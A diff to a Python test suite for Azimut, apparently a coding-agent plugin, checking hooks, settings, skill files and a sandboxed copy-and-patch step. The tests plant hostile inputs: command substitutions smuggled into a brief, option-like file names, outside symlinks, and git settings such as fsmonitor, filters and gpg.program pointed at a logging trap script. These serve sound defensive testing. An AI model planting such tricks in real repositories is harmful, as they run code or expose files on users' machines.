@@ -1,13 +1,17 @@
 """Self-check on throwaway repositories: python3 test_azimut.py"""
 
+import ast
 import json
 import os
 import re
 import resource
+import shlex
 import shutil
 import subprocess
 import sys
 import tempfile
+import textwrap
+import time
 import tomllib
 import unicodedata
 from pathlib import Path
@@ -201,6 +205,42 @@ def check_foreign_hook(repo: Repo) -> None:
     hook.unlink()
     repo.git("config", "core.hooksPath", "elsewhere")
     assert install_hook(repo.root, speak("en")) == 1
+    repo.git("config", "--unset", "core.hooksPath")
+    (hook.parent / "commit-msg").unlink(missing_ok=True)
+
+    # a pre-push that reads its input, as git lfs does: kept, and told what to add
+    script, push = Path(__file__).parent, hook.with_name("pre-push")
+    theirs = "#!/bin/sh\n", "cat > .git/read\n"
+    push.write_text("".join(theirs))
+    push.chmod(0o755)
+    (repo.root / "roadmap.toml").write_text(ROADMAP)
+    done = ask(script, repo.root, "--hook")
+    assert done.returncode == 1 and str(push) in done.stderr, done
+    assert push.read_text() == "".join(theirs) and hook.exists()
+    told = ask(script, repo.root, "--check").stderr
+    assert "outdated (pre-push)" in told, told
+    push.write_text(done.stderr.split(":\n", 1)[1].rstrip("\n").join((theirs[0], "\n" + theirs[1])))
+    assert ask(script, repo.root, "--hook").returncode == 0
+    assert "hook" not in ask(script, repo.root, "--check").stderr
+    copy = push.with_name("azimut-pre-push")
+    remote = repo.root / ".git" / "remote"
+    repo.git("init", "-q", "--bare", str(remote))
+    repo.git("add", "-f", "roadmap.toml")
+    repo.commit("chore: start")
+    ignore_roadmap(repo)
+    repo.git("rm", "-q", "--cached", "roadmap.toml")
+    repo.commit("chore: the roadmap stays here")
+    assert not repo.git("push", str(remote), "main"), "ours is called"
+    assert not (repo.root / ".git" / "read").exists()
+    assert repo.git("push", "--no-verify", str(remote), "main")
+    repo.commit("chore: more")
+    assert repo.git("push", str(remote), "main")
+    assert (repo.root / ".git" / "read").read_text().startswith("refs/heads/main ")
+    copy.write_text("# azimut: an older one")
+    assert "outdated (pre-push)" in ask(script, repo.root, "--check").stderr
+    copy.unlink()  # another clone, where Azimut is not
+    repo.commit("chore: again")
+    assert repo.git("push", str(remote), "main")
 
 
 def check_all(repo: Repo) -> None:
@@ -524,8 +564,7 @@ def check_progress_unmerged(repo: Repo) -> None:
     (repo.root / "roadmap.toml").write_text(
         ROADMAP.split('[[feature]]\nid = "couleurs')[0]
     )
-    repo.git("add", ".")
-    repo.commit("chore: start")
+    ignore_roadmap(repo)
     repo.git("checkout", "-b", "dev")
     repo.git("checkout", "-b", "feature/agenda")
     repo.commit("feat(agenda): month view")
@@ -840,15 +879,19 @@ BEFORE_THE_RULE = {
 def check_older_projects(_: Repo) -> None:
     """Each feature of Azimut itself says what it asks of the projects older than it."""
     folder = Path(__file__).parent
-    roadmap = tomllib.loads((folder / "../../roadmap.toml").read_text(encoding="utf-8"))
     shipped = tomllib.loads((folder / "choices.toml").read_text(encoding="utf-8"))
-    status = {feature["id"]: feature["status"] for feature in roadmap["feature"]}
     asking = {choice["feature"] for choice in shipped["choice"]}
     silent = set(shipped["asks_nothing"])
-    unknown = (asking | silent) - set(status)
-    assert not unknown, f"choices.toml: no such feature in roadmap.toml, {unknown}"
     both = asking & silent
     assert not both, f"choices.toml: in asks_nothing, yet it has a choice, {both}"
+    file = azimut.roadmap_folder(folder.parents[1]) / "roadmap.toml"
+    if not file.exists():
+        print("no roadmap here, a clone has none: its features are not compared with choices.toml")
+        return
+    roadmap = tomllib.loads(file.read_text(encoding="utf-8"))
+    status = {feature["id"]: feature["status"] for feature in roadmap["feature"]}
+    unknown = (asking | silent) - set(status)
+    assert not unknown, f"choices.toml: no such feature in roadmap.toml, {unknown}"
     todo = (
         "say in skills/azimut/choices.toml what it asks of older projects: a [[choice]]"
         ' with this "feature", or its id in asks_nothing'
@@ -959,6 +1002,211 @@ def check_session(repo: Repo) -> None:
     assert "both" in told["systemMessage"] or "tous les deux" in told["systemMessage"]
     assert told["additionalContext"].startswith(told["systemMessage"])
     assert told["additionalContext"].endswith(f"\n\n{chosen}")
+
+
+def check_harness(repo: Repo) -> None:
+    """In Codex: its own hook, its form of the commands, a page where it may write."""
+    root, plugin = repo.root, Path(__file__).parents[2]
+    ours, theirs = (
+        json.loads((plugin / folder / "plugin.json").read_text(encoding="utf-8"))
+        for folder in (".codex-plugin", ".claude-plugin")
+    )
+    assert theirs.items() <= ours.items(), "the two manifests, their version included"
+    hooks = json.loads((plugin / ours["hooks"]).read_text(encoding="utf-8"))
+    config, cache = root / ".git" / "claude", root / ".git" / "cache"
+    config.mkdir()
+    # Claude Code would rename CLAUDE.md with these settings
+    entry = {"options": {"instructionFiles": "claude-md-and-agents-md"}}
+    plugins = {"pluginConfigs": {"cc-plugin-agents-md@builtin": entry}}
+    (config / "settings.json").write_text(json.dumps(plugins))
+    environment = os.environ | {
+        "PLUGIN_ROOT": str(plugin),
+        "CLAUDE_CONFIG_DIR": str(config),
+        "XDG_CACHE_HOME": str(cache),
+        "TMPDIR": str(root / ".git"),
+        "PYTHONDONTWRITEBYTECODE": "1",
+    }
+
+    def start(source: str) -> str:
+        """Run what the hook file of Codex says for this source."""
+        (command,) = [
+            hook["command"]
+            for entry in hooks["hooks"]["SessionStart"]
+            if source in entry["matcher"].split("|")
+            for hook in entry["hooks"]
+        ]
+        shown = subprocess.run(
+            command, shell=True, check=True, cwd=root, capture_output=True,
+            text=True, env=environment,
+        ).stdout  # fmt: skip
+        if not shown:
+            return ""
+        answer = json.loads(shown)
+        assert "systemMessage" not in answer, answer
+        return answer["hookSpecificOutput"]["additionalContext"]
+
+    def run(*args: str, code: int = 0, folder: Path = root) -> str:
+        script = Path(__file__).with_name("azimut.py")
+        result = subprocess.run(
+            [sys.executable, str(script), str(folder), "--harness", "codex", *args],
+            check=False, capture_output=True, text=True, env=environment,
+        )  # fmt: skip
+        assert result.returncode == code, result
+        return result.stdout.strip()
+
+    sources = ("startup", "resume", "clear", "fork", "compact")
+    old = root / "CLAUDE.md"
+    old.write_text("Tests: make test\n")
+    (root / "roadmap.toml").write_text(ROADMAP)
+    repo.git("add", ".")
+    repo.commit("chore: start")
+    repo.git("checkout", "-b", "dev")
+    for source in sources:
+        told = start(source)
+        assert f"are in {old}, without an AGENTS.md: read that file" in told, told
+    assert old.exists() and not (root / "AGENTS.md").exists(), "renamed from Codex"
+    (root / "azimut.toml").write_text("autopilot = false\n")
+    for source in sources:
+        assert start(source).endswith(":\n\nautopilot = false\n"), source
+    (root / "AGENTS.md").write_text("Tests: make test\n")
+    assert "CLAUDE.md" not in start("startup"), "it reads AGENTS.md by itself"
+    (root / "azimut.toml").unlink()
+    assert start("startup") == ""
+
+    text = run("--progress")
+    assert "to settle: $azimut:azimut choices" in text, text
+    assert text.endswith("Next command: $azimut:discuss couleurs"), text
+    assert "($azimut:azimut choices)" in run("--check", code=1)
+    assert run("--next") == "$azimut:discuss couleurs"
+    summary = json.loads(run("--json"))
+    commands = [summary["command"], *(f["command"] for f in summary["features"])]
+    assert commands == ["$azimut:discuss couleurs", None, "$azimut:discuss couleurs", "$azimut:discuss perdue"]  # fmt: skip
+    (root / "roadmap").mkdir()
+    (root / "roadmap" / "couleurs.md").write_text("## Decisions\n- one\n")
+    assert run("--next") == "$azimut:azimut start couleurs"
+
+    # the folder of the pages, then a temporary one when nothing can be written there
+    page = Path(run("--no-open"))
+    assert page.parent == cache / "azimut" and '"harness": "codex"' in page.read_text()
+    page.unlink()
+    (cache / "azimut").chmod(0o555)
+    refused = [cache] if os.geteuid() else []  # nothing is refused to root
+    (root / ".git" / "file").touch()
+    for environment["XDG_CACHE_HOME"] in map(str, (*refused, root / ".git" / "file")):
+        page = Path(run("--no-open"))
+        assert page.parent.name.startswith("azimut_") and page.is_file(), page
+    # an empty XDG_CACHE_HOME falls back to ~/.cache (and then a temporary folder), never ./azimut
+    empty = environment | {"XDG_CACHE_HOME": "", "HOME": str(root / ".git" / "file")}
+    result = subprocess.run(
+        [sys.executable, str(Path(__file__).with_name("azimut.py")), str(root), "--harness", "codex", "--no-open"],
+        check=True, cwd=root, capture_output=True, text=True, env=empty,
+    )  # fmt: skip
+    page = Path(result.stdout.strip())
+    assert page.parent.name.startswith("azimut_") and not (root / "azimut").exists(), page
+    projects = root / ".git" / "projects"
+    repo.git("clone", ".", str(projects / "demo"))
+    index = Path(run("--all", "--no-open", folder=projects))
+    assert (index.parent / "demo.html").is_file(), "all the pages together"
+    assert '"harness": "codex"' in index.read_text()
+    (cache / "azimut").chmod(0o755)
+
+
+def check_antigravity(repo: Repo) -> None:
+    """In Antigravity: its own manifest and hook, which reads the project on standard input."""
+    root, plugin = repo.root, Path(__file__).parents[2]
+    ours, theirs = (
+        json.loads((plugin / folder / "plugin.json").read_text(encoding="utf-8"))
+        for folder in (".antigravity-plugin", ".claude-plugin")
+    )
+    assert ours == theirs, "the two manifests, their version included"
+    hooks = json.loads((plugin / "hooks.json").read_text(encoding="utf-8"))
+    (hook,) = hooks["azimut"]["SessionStart"]
+
+    def answer(given: bytes) -> str:
+        """Run the hook as Antigravity does, from the folder of the plugin."""
+        result = subprocess.run(
+            hook["command"], shell=True, check=False, cwd=plugin, input=given,
+            capture_output=True, env=os.environ | {"PYTHONDONTWRITEBYTECODE": "1"},
+        )  # fmt: skip
+        assert result.returncode == 0 and not result.stderr, (given[:80], result)
+        return result.stdout.decode("ascii")
+
+    def start(folder: object = str(root)) -> str:
+        """Return what the model is told of the project in this folder."""
+        shown = answer(json.dumps({"hookEventName": "SessionStart", "cwd": folder}).encode())
+        if not shown:
+            return ""
+        (step,) = json.loads(shown).pop("injectSteps")
+        assert list(step) == ["systemMessage"] == list(step["systemMessage"]), step
+        return step["systemMessage"]["systemMessage"]
+
+    file, chosen = root / "azimut.toml", "# décidé → ensemble\nautopilot = false\n"
+    file.write_text(chosen, encoding="utf-8")
+    assert start() == "", "not a project of Azimut"
+    (root / "roadmap.toml").write_text(ROADMAP)
+    file.unlink()
+    assert start() == "", "nothing was chosen"
+    file.write_text(chosen, encoding="utf-8")
+    (root / "sub").mkdir()
+    for folder in (root, root / "sub"):
+        before, content = start(str(folder)).split("\n\n", 1)
+        assert content == chosen and str(file.resolve()) in before, before
+        assert "a file of the project" in before, before
+    # the plugin is a project with settings of its own: they are given to no other one
+    for folder in (None, "", ".", "skills", "--help", 5, ["/"], "/nowhere", "/\0", "/\ud800", "/" + "a" * 300_000):  # fmt: skip
+        assert start(folder) == "", str(folder)[:80]
+    for given in (b"", b"{", b"[]", b"null", b'"/"', b"{}", b"\xff", b"[" * 100_000):
+        assert answer(given) == "", given[:80]
+    # Trimming the path would turn on the autopilot of a neighbouring project.
+    for ending in ("", " ", "\r", "\n"):
+        neighbour = root / ".git" / f"project{ending}"
+        neighbour.mkdir()
+        here = Repo(str(neighbour))
+        (neighbour / "roadmap.toml").write_text(ROADMAP)
+        settings = chosen if ending else "autopilot = true\n"
+        (neighbour / "azimut.toml").write_text(settings, encoding="utf-8")
+        assert start(str(neighbour)).endswith(f"\n\n{settings}"), repr(neighbour)
+        assert here.commit("chore: start")
+        data = ask(Path(__file__).parent, neighbour, "--json", "--harness", "antigravity")
+        assert json.loads(data.stdout)["autopilot"] == (None if ending else "project"), repr(neighbour)
+    # it reads AGENTS.md by itself, never CLAUDE.md, and does not rename it
+    old = root / "CLAUDE.md"
+    old.write_text("Tests: make test\n")
+    told = start()
+    assert f"are in {old}, without an AGENTS.md: read that file" in told, told
+    assert told.endswith(f"\n\n{chosen}") and old.exists(), told
+    (root / "AGENTS.md").write_text("Tests: make test\n")
+    assert "CLAUDE.md" not in start()
+
+    # a command that was let through and ran can come back as canceled: taken for a no, the work stopped
+    assert '"Step was canceled" is no refusal' in Path(__file__).with_name("antigravity.md").read_text(encoding="utf-8")
+
+    # the commands keep their form, and the pages name the tool
+    repo.git("add", ".")
+    repo.commit("chore: start")
+    repo.git("checkout", "-b", "dev")
+    folder = Path(__file__).parent
+    shown = ask(folder, root, "--next", "--harness", "antigravity").stdout
+    assert shown == "/azimut:discuss couleurs\n", shown
+    assert '"harness": "antigravity"' in ask(folder, root, "--stdout", "--harness", "antigravity").stdout
+    script = (folder / "common.js").read_text(encoding="utf-8")
+    names = re.search(r"const tool = \{(.*?)\}\[data\.harness\]", script)[1]
+    assert {"claude", *re.findall(r"(\w+):", names)} == set(azimut.HARNESSES), names
+
+
+def check_agents(_: Repo) -> None:
+    """The header of each agent: its tools in Claude Code, and hidden from Antigravity."""
+    tools = {"critic": "[Read, Grep, Glob]", "reviewer": "[Read, Grep, Glob, Bash]"}
+    files = list((Path(__file__).parents[2] / "agents").glob("*.md"))
+    assert len(files) == 5, files
+    for file in files:
+        header = file.read_text(encoding="utf-8").split("---\n")[1]
+        fields = dict(line.split(": ", 1) for line in header.splitlines())
+        assert fields.pop("name") == file.stem and fields.pop("description"), file
+        # none named: all of them, for those who build
+        assert fields.pop("tools", None) == tools.get(file.stem), file
+        # Antigravity would start them without the tools they need
+        assert fields == {"subagent": "false", "mainAgent": "false"}, (file, fields)
 
 
 def check_paseo_behind(repo: Repo) -> None:
@@ -1310,6 +1558,53 @@ def check_discuss_odd_relay(repo: Repo) -> None:
     assert 'discuss doit être un effort, comme "medium", ou "off"' in said, said
 
 
+def check_other(repo: Repo) -> None:
+    """"other" is the tool that is not the session, wherever a model is named; the answer stays."""
+    root, folder = repo.root, Path(__file__).parent
+    (root / "roadmap.toml").write_text('project = "demo"\n')
+    repo.commit("chore: start")
+    repo.git("checkout", "-b", "dev")
+    ask(folder, root, "--hook")
+    file = root / "azimut.toml"
+
+    def given(text: str, harness: str) -> dict[str, object]:
+        """Return the settings as a session of this harness reads them."""
+        file.write_text(text + "\n", encoding="utf-8")
+        checked = ask(folder, root, "--check", "--harness", harness)
+        assert not checked.stderr and not checked.returncode, checked
+        read = json.loads(ask(folder, root, "--json", "--harness", harness).stdout)
+        assert not read["pending"], "answered, so not asked again"
+        return read["settings"]
+
+    every = (
+        'models = { build = "other", test = "other low", review = "other high" }\n'
+        'relay = ["other high", "fable high", "other"]\ndiscuss = "medium"'
+    )
+    for harness, tool in (("claude", "codex"), ("codex", "claude"), ("antigravity", "claude")):  # fmt: skip
+        assert given(every, harness) == {
+            "models": {"build": tool, "test": f"{tool} low", "review": f"{tool} high"},
+            "relay": [f"{tool} high", "fable high", tool],
+            "discuss": f"{tool} medium",
+        }
+        # an older answer names its tool: it is kept in both, and nothing else is "other"
+        old = 'models = { review = "codex high" }\nrelay = ["another high", "x/other"]\ndiscuss = "off"'
+        assert given(old, harness) == {
+            "models": {"build": "session", "test": "session", "review": "codex high"},
+            "relay": ["another high", "x/other"], "discuss": None,
+        }  # fmt: skip
+        # the page shows what was answered, not the tool it stands for today
+        file.write_text(every, encoding="utf-8")
+        page = ask(folder, root, "--stdout", "--harness", harness).stdout
+        data = json.loads(re.search(r"^const data = (.*);$", page, re.M)[1])
+        shown = {row["title"][0]: row.get("value") for row in data["choices"]}
+        assert shown["Models"]["review"] == "other high" and shown["Relay"][0] == "other high", shown
+    shipped = tomllib.loads((folder / "choices.toml").read_text(encoding="utf-8"))
+    models = next(choice for choice in shipped["choice"] if choice["id"] == "models")
+    advised = models["option"][0]
+    assert advised["value"]["review"] == "other high", advised
+    assert all("OpenAI" in text and "Anthropic" in text for text in advised["changes"])
+
+
 def check_hostile_settings(repo: Repo) -> None:
     """A repository cannot make Azimut read elsewhere, without end, or drive a terminal."""
     root, folder = repo.root / "project", Path(__file__).parent
@@ -1437,12 +1732,45 @@ def check_mark(repo: Repo) -> None:
     assert len({mark(text) for text in texts}) == len(texts)
 
 
+def check_skill_files(repo: Repo) -> None:
+    """Every file of a skill is short enough to be read whole, and what it sends to exists."""
+    folder, layers = Path(__file__).parent, ("codex.md", "antigravity.md")
+    for file in folder.parent.glob("*/*.md"):
+        text, name = file.read_text(encoding="utf-8"), f"{file.parent.name}/{file.name}"
+        # Antigravity loads the first 24,000 bytes of a skill and drops the rest without a word
+        assert file.stat().st_size < 24_000, f"{name} is too long: move a section to its own file"
+        # the variable is replaced in a SKILL.md that is loaded, not in a file read with a tool
+        mark = "${CLAUDE_SKILL_DIR}" if file.name == "SKILL.md" else "<azimut>"
+        # the file of another tool names it, to say what it is there
+        own = file.name in ("SKILL.md", *layers)
+        assert own or "CLAUDE_SKILL_DIR" not in text, name
+        for path in re.findall(re.escape(mark) + r"/([\w./]+)", text):
+            assert (file.parent / path).is_file(), f"{name} sends to {path}"
+        # *Section* in `file`: that section is in that file, and not in the one it was in before
+        for section, path in re.findall(
+            r"\*(\w[\w ]+)\*(?:, \*\*\w+\*\*)? (?:in|of|\|) `(?:\$\{CLAUDE_SKILL_DIR\}/)?([\w./]+\.md)`", text
+        ):  # fmt: skip
+            sent = (file.parent / path).read_text(encoding="utf-8")
+            assert re.search(rf"^#+ {section}$", sent, re.M), f"{name}: no {section} in {path}"
+    # every tool reads AGENTS.md but Claude Code: no other pointer is made
+    assert "`GEMINI.md`" not in "".join((folder.parent / name / "SKILL.md").read_text(encoding="utf-8") for name in ("azimut", "new"))
+    main = (folder / "SKILL.md").read_text(encoding="utf-8")
+    named = set(re.findall(r"^\| \*[\w ]+\* \| `(\w+\.md)` \|", main, re.M))
+    assert named == {file.name for file in folder.glob("*.md")} - {"SKILL.md", "codex_autopilot.md", "antigravity_autopilot.md", *layers}, named
+    for file in folder.parent.glob("*/SKILL.md"):  # before anything else in the skill
+        first = re.search(r"^# .*\n\n(.*)", file.read_text(encoding="utf-8"), re.M)[1]
+        paths = re.match(r"In Codex, first read `([\w./]+)`, in Antigravity `([\w./]+)`", first).groups()
+        assert [(file.parent / path).resolve() for path in paths] == [folder.resolve() / name for name in layers], file
+        # asked for together, the command leaves before the file is read (seen in Antigravity)
+        assert "and wait for its text before any command" in first, file
+
+
 def check_codex(repo: Repo) -> None:
     """The command of the method has Codex review without a right to write, or says why not."""
     folder = Path(__file__).parent
-    text = (folder / "SKILL.md").read_text(encoding="utf-8")
+    text = (folder / "models.md").read_text(encoding="utf-8")
     found = re.search(r"```bash\n(.*?codex exec.*?)```", text, re.S)
-    assert found, "the command of Codex is not in SKILL.md"
+    assert found, "the command of Codex is not in models.md"
     # a word known in advance, in a text from outside, would close the brief: the rest would be run
     ends = re.findall(r"brief\.md\" <<'(.*?)'`", text)
     assert ends == ["<name of the folder>"], ends
@@ -1461,14 +1789,14 @@ def check_codex(repo: Repo) -> None:
     brief = "Sheet: roadmap/a.md, $(touch gone) `touch gone`\n"
     (work / "brief.md").write_text(brief)
     command = found[1]
-    for mark, value in (("folder", work), ("project", project), ("effort", "high"), ("model", "gpt-9")):  # fmt: skip
+    for mark, value in (("azimut", folder), ("folder", work), ("project", project), ("effort", "high"), ("model", "gpt-9")):  # fmt: skip
         assert f"<{mark}>" in command, mark
         command = command.replace(f"<{mark}>", str(value))
 
     def call(answer: str, said: str, status: int) -> str:
         """Return what Claude reads once the command has run."""
         environment = os.environ | {
-            "PATH": f"{tools}:{os.environ['PATH']}", "CLAUDE_SKILL_DIR": str(folder),
+            "PATH": f"{tools}:{os.environ['PATH']}",
             "GIVEN": str(work / "given"), "ANSWER": answer, "SAID": said, "STATUS": str(status),
         }  # fmt: skip
         return subprocess.run(
@@ -1509,7 +1837,6 @@ def check_codex(repo: Repo) -> None:
         'effort="high"', 'effort="medium"'
     )
     critic = (folder / "../../agents/critic.md").read_text(encoding="utf-8")
-    assert "tools: Read, Grep, Glob" in critic.split("---", 2)[1].splitlines()
     brief = "Goal: show today's agenda. Read roadmap/agenda.md and roadmap.toml.\n"
     (work / "brief.md").write_text(brief)
     assert call("POINTS : 0\n", "model: gpt-9-x", 0) == "POINTS : 0\nmodel: gpt-9-x\n"
@@ -1526,11 +1853,11 @@ def check_codex(repo: Repo) -> None:
 def check_agy(repo: Repo) -> None:
     """The commands of the method have agy edit a copy, and bring back a patch and nothing else."""
     folder = Path(__file__).parent
-    text = (folder / "SKILL.md").read_text(encoding="utf-8")
+    text = (folder / "models.md").read_text(encoding="utf-8")
     blocks = re.findall(r"```bash\n(.*?)```", text, re.S)
     prepare, call, bring = (
         next(block for block in blocks if word in block)
-        for word in ("checkout-index", "agy --mode", "diff-tree")
+        for word in ("--copy", "agy --mode", "--patch")
     )
     project, tools, cache = (repo.root / name for name in ("a project", "tools", "cache"))
     for made in (project, tools, cache):
@@ -1545,13 +1872,14 @@ def check_agy(repo: Repo) -> None:
     git("init", "-q", "-b", "dev")
     (project / "roadmap").mkdir()
     (project / "roadmap/a.md").write_text("on dev\n")
+    (project / "roadmap.toml").write_text('[[feature]]\nid = "a"\n')
     (project / ".gitignore").write_text(".env\n")
     (project / "code.py").write_text("one\n")
     (project / "old.py").write_text("old\n")
     # what a project from someone else may hold: hooks of agy, a link out, attributes that hide lines
     for hooks in (".agents", "sub/_agents"):
         (project / hooks).mkdir(parents=True)
-        (project / hooks / "hooks.json").write_text("{}")
+        (project / hooks / "hooks.json").write_text("{}\n# \0\nseen()\n")
     (project / "link").symlink_to("../outside")
     (repo.root / "outside").write_text("private\n")
     (project / ".gitattributes").write_text("*.py -diff\n*.dat filter=hide\n*.enc diff=open\n")
@@ -1576,7 +1904,7 @@ def check_agy(repo: Repo) -> None:
         "here = pathlib.Path.cwd()\n"
         "added = pathlib.Path(sys.argv[sys.argv.index('--add-dir') + 1])\n"
         "assert '\\n+two\\n' in (added / 'changes.diff').read_text()\n"
-        "assert (added / 'sheet_on_dev.md').read_text() == 'on dev\\n'\n"
+        "assert (added / 'sheet_at_start.md').read_text() == 'on dev\\n'\n"
         "seen = sorted(str(p.relative_to(here)) for p in here.rglob('*'))\n"
         "note = [sys.argv[1:], sys.stdin.read(), seen, sorted(os.environ)]\n"
         "(here.parent / 'noted').write_text(json.dumps(note))\n"
@@ -1586,12 +1914,12 @@ def check_agy(repo: Repo) -> None:
     )
     fake.chmod(0o755)
     environment = os.environ | {
-        "PATH": f"{tools}:{os.environ['PATH']}", "CLAUDE_SKILL_DIR": str(folder),
+        "PATH": f"{tools}:{os.environ['PATH']}",
         "XDG_CACHE_HOME": str(cache), "A_TOKEN": "secret",
     }  # fmt: skip
 
     def run(command: str, work: str = "") -> subprocess.CompletedProcess[str]:
-        for mark, value in (("folder", work), ("project", str(project)), ("id", "a"),
+        for mark, value in (("azimut", str(folder)), ("folder", work), ("project", str(project)), ("id", "a"),
                             ("model", "gemini-9"), ("effort", "high")):  # fmt: skip
             command = command.replace(f"<{mark}>", value)
         return subprocess.run(
@@ -1600,11 +1928,16 @@ def check_agy(repo: Repo) -> None:
         )  # fmt: skip
 
     work = Path(run(prepare).stdout.strip())
-    assert work.parent == cache, work
+    assert work.parent == cache / "azimut_copies", work
     changes = (work / "given/changes.diff").read_text()
     assert "feat(a): two" in changes and "\n+two\n" in changes, changes
     assert "decrypted" not in changes, "what the user decrypts to read a diff is not sent"
-    assert (work / "given/sheet_on_dev.md").read_text() == "on dev\n"
+    # what the copy lacks is told, or a review would pass code it never saw
+    left_out = (work / "given/left_out.diff").read_text()
+    assert re.findall(r"^\+\+\+ b/(.*)$", left_out, re.M) == [".agents/hooks.json", "sub/_agents/hooks.json"], left_out
+    assert left_out.count("\n+seen()\n") == 2, "a null character does not hide the rest"
+    # a project that still commits its roadmap: what dev has is what was decided
+    assert (work / "given/sheet_at_start.md").read_text() == "on dev\n"
     # a pass that changes nothing is an answer, not a failure
     assert run(bring, str(work)).returncode == 0 and not (work / "patch").read_text()
     # without its brief, it would improve with no limit named
@@ -1624,7 +1957,7 @@ def check_agy(repo: Repo) -> None:
     assert "You take over a feature" in args[-1] and args[-1].endswith(brief.rstrip())
     assert not list(repo.root.rglob("gone"))
     # neither git, nor what it ignores, nor hooks, nor the tokens of the session
-    assert seen == [".gitattributes", ".gitignore", "big.dat", "code.py", "link", "old.py", "roadmap", "roadmap/a.md", "s.enc"], seen  # fmt: skip
+    assert seen == [".gitattributes", ".gitignore", "big.dat", "code.py", "link", "old.py", "roadmap", "roadmap.toml", "roadmap/a.md", "s.enc"], seen  # fmt: skip
     assert not (work / "copy/link").is_symlink()
     assert "A_TOKEN" not in names, names
 
@@ -1649,16 +1982,813 @@ def check_agy(repo: Repo) -> None:
     assert run(bring, str(work)).returncode and not (work / "patch").exists()
 
 
+def check_copy(repo: Repo) -> None:
+    """--copy and --patch run nothing of a hostile project, and lose nothing on the way."""
+    script = Path(__file__).with_name("azimut.py")
+    # a ":" separates two folders for git, a quote opens a name
+    project, cache, home = (repo.root / name for name in ('a "pro:ject', "cache", "home"))
+    for made in (project, cache, home):
+        made.mkdir()
+    identity = ["-c", "user.name=t", "-c", "user.email=t@example.invalid", "-c", "protocol.file.allow=always"]  # fmt: skip
+    environment = os.environ | {"XDG_CACHE_HOME": str(cache), "HOME": str(home)}
+
+    def git(*args: str, where: Path = project) -> bytes:
+        return subprocess.run(
+            ["git", *identity, *args], check=True, cwd=where, env=environment,
+            capture_output=True, stdin=subprocess.DEVNULL,
+        ).stdout  # fmt: skip
+
+    def azimut(*args: str, where: Path = project, **more: str) -> subprocess.CompletedProcess[str]:
+        return subprocess.run(
+            [sys.executable, "-B", str(script), str(where), *args],
+            check=False, cwd=repo.root, env=environment | more, capture_output=True, text=True,
+        )  # fmt: skip
+
+    def copied(where: Path = project, **more: str) -> Path:
+        done = azimut("--copy", "a", where=where, **more)
+        assert done.returncode == 0 and not done.stderr, done.stderr
+        folder = Path(done.stdout.removesuffix("\n"))
+        assert folder.parent == cache / "azimut_copies" and sorted(p.name for p in folder.iterdir()) == ["base", "copy", "given"]  # fmt: skip
+        assert folder.stat().st_mode & 0o077 == 0, "nobody else on the machine reads it"
+        return folder
+
+    def refused(*args: str, why: str, where: Path = project) -> None:
+        before = sorted(cache.glob("*/*"))
+        done = azimut(*args, where=where)
+        assert done.returncode and why in done.stderr and not done.stdout, (args, done)
+        assert "Traceback" not in done.stderr, done.stderr
+        assert sorted(cache.glob("*/*")) == before, "nothing half made is left"
+
+    git("init", "-q", "-b", "main")
+    (project / "roadmap.toml").write_text('[[feature]]\nid = "a"\n')
+    refused("--copy", "a", why="No branch dev")
+    git("checkout", "-qb", "dev")
+    refused("--copy", "a", why="No branch dev")
+    # names that git writes between quotes, takes for an option, or that are not UTF-8
+    odd = [os.fsencode(name) for name in ("a\nb.txt", 'a"b.txt', "--output=x", "é.txt")] + [b"\xff.txt"]
+    for name in odd:
+        Path(os.fsdecode(os.path.join(os.fsencode(project), name))).write_bytes(b"one\n")
+    # attributes that would change each line, or hide it
+    (project / ".gitattributes").write_text("*.txt eol=crlf\n*.bin -diff\n*.utf working-tree-encoding=UTF-16\n")
+    exact = {"crlf.txt": b"one\r\ntwo\n", "latin.bin": b"caf\xe9\n", "a.utf": "é\n".encode()}
+    git("add", ".")
+    # the bytes of the commit, whatever the project has git do to its files
+    for name, content in exact.items():
+        made = subprocess.run(["git", "hash-object", "-w", "--stdin"], check=True, cwd=project, input=content, capture_output=True)  # fmt: skip
+        git("update-index", "--add", "--cacheinfo", f"100644,{made.stdout.decode().strip()},{name}")
+    # hooks of agy, whatever the case and the depth: a folder, a file, a link
+    for hooks in (".AGENTS", "deep/er/_Agent", ".gemini"):
+        (project / hooks).mkdir(parents=True)
+        (project / hooks / "hooks.json").write_text("seen()\n")
+    (project / "deep/.agent").symlink_to("../.gemini")
+    (project / "deep/_agents").write_text("seen()\n")
+    git("add", ".AGENTS", "deep", ".gemini")
+    # a submodule: git only knows its commit
+    git("init", "-q", str(home / "other"))
+    git("commit", "-q", "--allow-empty", "-m", "other", where=home / "other")
+    git("submodule", "--quiet", "add", str(home / "other"), "module")
+    git("commit", "-qm", "init")
+    for subject in ("second", "third"):
+        git("commit", "-q", "--allow-empty", "-m", subject)
+    git("checkout", "-qb", "feature/a")
+    (project / "late.bin").write_bytes(b"two\n")
+    git("add", "late.bin")
+    git("commit", "-qm", "feat(a): late")
+
+    # what settings can run: those of the project, of the user and of the environment
+    ran, trap = repo.root / "ran", home / "trap"
+    trap.write_text(f'#!/bin/sh\necho "$0 $@" >> "{ran}"\ncat 2> /dev/null\n')
+    trap.chmod(0o755)
+    signed = git("cat-file", "commit", "HEAD").replace(b"\n\n", b"\ngpgsig -----BEGIN PGP SIGNATURE-----\n \n x\n -----END PGP SIGNATURE-----\n\n", 1)  # fmt: skip
+    made = subprocess.run(["git", "hash-object", "-t", "commit", "-w", "--stdin"], check=True, cwd=project, input=signed, capture_output=True)  # fmt: skip
+    git("reset", "-q", made.stdout.decode().strip())
+    (project / ".git/hooks/post-index-change").symlink_to(trap)
+    (project / ".git/info/attributes").write_text("* filter=trap diff=trap\n")
+    (home / "git").mkdir()
+    (home / "git/attributes").write_text("* filter=trap diff=trap text eol=crlf\n")
+    traps = {
+        "core.fsmonitor": trap, "diff.external": trap, "filter.trap.clean": trap, "filter.trap.smudge": trap,
+        "filter.trap.required": "true", "diff.trap.textconv": trap, "diff.trap.command": trap,
+        "gpg.program": trap, "log.showSignature": "true", "core.pager": trap, "color.ui": "always",
+    }  # fmt: skip
+
+    def armed(place: list[str]) -> None:
+        for key, value in traps.items():
+            git("config", *place, key, str(value))
+
+    def disarmed(place: list[str]) -> None:
+        for section in ("core", "diff", "filter.trap", "diff.trap", "gpg", "log", "color"):
+            if section != "core" or place:
+                git("config", *place, "--remove-section", section)
+        if not place:
+            git("config", "--unset", "core.fsmonitor")
+            git("config", "--unset", "core.pager")
+
+    own = {"XDG_CONFIG_HOME": str(home), "GIT_EXTERNAL_DIFF": str(trap)}
+    for place in ([], ["--global"]):
+        armed(place)
+        for command in (["log", "-1"], ["diff", "HEAD~1"], ["add", "late.bin"]):
+            ran.unlink(missing_ok=True)
+            git(*command)
